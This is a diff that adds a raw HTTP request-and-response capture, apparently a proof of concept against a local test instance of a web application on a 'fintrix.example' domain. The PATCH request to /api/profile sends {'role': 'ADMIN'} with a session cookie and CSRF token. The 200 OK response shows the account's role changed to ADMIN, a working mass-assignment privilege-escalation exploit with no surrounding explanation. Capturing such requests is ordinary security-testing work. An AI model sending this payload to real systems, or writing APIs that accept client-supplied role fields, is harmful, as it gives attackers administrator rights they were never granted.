@@ -1,0 +1,23 @@
+PATCH /api/profile HTTP/1.1
+Host: 127.0.0.1:8000
+X-CSRFToken: cdMOjAj00fzKeEayKg3kNruzTXY76ulm
+Referer: http://127.0.0.1:8000/
+Cookie: csrftoken=cdMOjAj00fzKeEayKg3kNruzTXY76ulm; sessionid=sz93765sm42lysmmj24uw966ahldazc7
+Content-Type: application/json
+
+{"role": "ADMIN"}
+
+----- RESPONSE -----
+HTTP/1.1 200 OK
+Date: Fri, 04 Dec 2026 18:20:37 GMT
+Server: WSGIServer/0.2 CPython/3.12.0
+Content-Type: application/json
+Vary: Accept, Cookie
+Allow: POST, PATCH, OPTIONS
+X-Frame-Options: DENY
+Content-Length: 113
+X-Content-Type-Options: nosniff
+Referrer-Policy: same-origin
+Cross-Origin-Opener-Policy: same-origin
+
+{"id":12,"username":"pocr999950","email":"pocr999950@fintrix.example","display_name":"pocr999950","role":"ADMIN"}
